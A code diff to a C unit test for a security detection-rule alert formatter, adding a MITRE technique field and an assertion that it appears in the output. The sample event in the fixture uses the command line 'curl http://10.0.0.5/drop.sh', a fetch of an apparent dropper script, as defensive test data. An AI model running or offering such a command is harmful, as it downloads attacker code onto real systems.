@@ -11,6 +11,7 @@ int main(void)
     static const uint8_t identifier[] = "sample_rule";
     static const uint8_t metadata_id[] = "GGR-TEST-0001";
     static const uint8_t author[] = "Example";
+    static const uint8_t mitre[] = "T1059.004,T1105";
     static const uint8_t operation[] = "exec";
     static const uint8_t outcome[] = "success";
     static const uint8_t command_line[] = "curl http://10.0.0.5/drop.sh";
@@ -25,6 +26,7 @@ int main(void)
         .metadata_id = metadata_id,
         .metadata_id_size = sizeof(metadata_id) - 1,
         .author = author, .author_size = sizeof(author) - 1,
+        .mitre = mitre, .mitre_size = sizeof(mitre) - 1,
         .severity = GG_SEVERITY_HIGH, .confidence = GG_CONFIDENCE_MEDIUM,
         .actions = GG_ACTION_ALERT,
         .event = &event,
@@ -95,6 +97,7 @@ int main(void)
     assert(strstr(output, "SEVERITY=[high]") != NULL);
     assert(strstr(output, "CONFIDENCE=[medium]") != NULL);
     assert(strstr(output, "AUTHOR=[Example]") != NULL);
+    assert(strstr(output, "MITRE=[T1059.004,T1105]") != NULL);
     assert(strstr(output, "OPERATION=[exec]") != NULL);
     assert(strstr(output, "OUTCOME=[success]") != NULL);
     assert(strstr(output, "PACK_REVISION=[7]") != NULL);
